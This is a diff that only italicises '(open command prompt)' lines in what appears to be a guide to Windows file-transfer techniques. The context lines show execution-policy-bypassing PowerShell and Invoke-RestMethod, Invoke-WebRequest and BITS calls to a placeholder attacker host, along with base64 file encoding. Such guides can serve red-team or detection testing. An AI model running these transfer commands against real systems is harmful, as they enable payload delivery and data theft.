@@ -39,7 +39,7 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -86,7 +86,7 @@ $tmp=($RFILE -replace "\..*",""); $f=((Get-ChildItem -Recurse -Force -Path $env:
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -152,7 +152,7 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -191,7 +191,7 @@ Invoke-RestMethod -UseBasicParsing -Uri "http://${ATT_HOST}:$ATT_PORT$ATT_PATH$R
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -231,7 +231,7 @@ Invoke-RestMethod -UseBasicParsing -Uri "https://${ATT_HOST}:$ATT_PORT$ATT_PATH$
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -292,7 +292,7 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -331,7 +331,7 @@ Invoke-WebRequest -UseBasicParsing -Uri "http://${ATT_HOST}:$ATT_PORT$ATT_PATH$R
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -371,7 +371,7 @@ Invoke-WebRequest -UseBasicParsing -Uri "https://${ATT_HOST}:$ATT_PORT$ATT_PATH$
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -439,7 +439,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -496,7 +496,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -574,7 +574,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -631,7 +631,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -696,7 +696,7 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -741,7 +741,7 @@ Start-BitsTransfer -Source "http://${ATT_HOST}:$ATT_PORT$ATT_PATH$RFILE" -Destin
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -802,7 +802,7 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -841,7 +841,7 @@ $RFILE="testfile_200MB";
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -872,7 +872,7 @@ $RFILE="testfile_200MB";
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -937,7 +937,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -987,7 +987,7 @@ $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]:
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1035,7 +1035,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1112,7 +1112,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1163,7 +1163,7 @@ $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]:
 
 **1. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1211,7 +1211,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1289,7 +1289,7 @@ echo -e "<?xml version=\"1.0\"?>\n<b64>$(cat $LFILE | base64 -w0)</b64>" > dl.xm
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1343,7 +1343,7 @@ echo -e "<?xml version=\"1.0\"?>\n<b64>$(cat $LFILE | base64 -w0)</b64>" > dl.xm
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1389,7 +1389,7 @@ echo -e "<?xml version=\"1.0\"?>\n<b64>$(cat $LFILE | base64 -w0)</b64>" > dl.xm
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1465,7 +1465,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt)
+*(open command prompt)*
 
 ```
 powershell.exe -ep bypass -nop
@@ -1522,7 +1522,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open PowerShell session**
 
-(open command prompt with **local administrative privileges**)
+*(open command prompt with **local administrative privileges**)*
 
 ```
 powershell.exe -ep bypass -nop
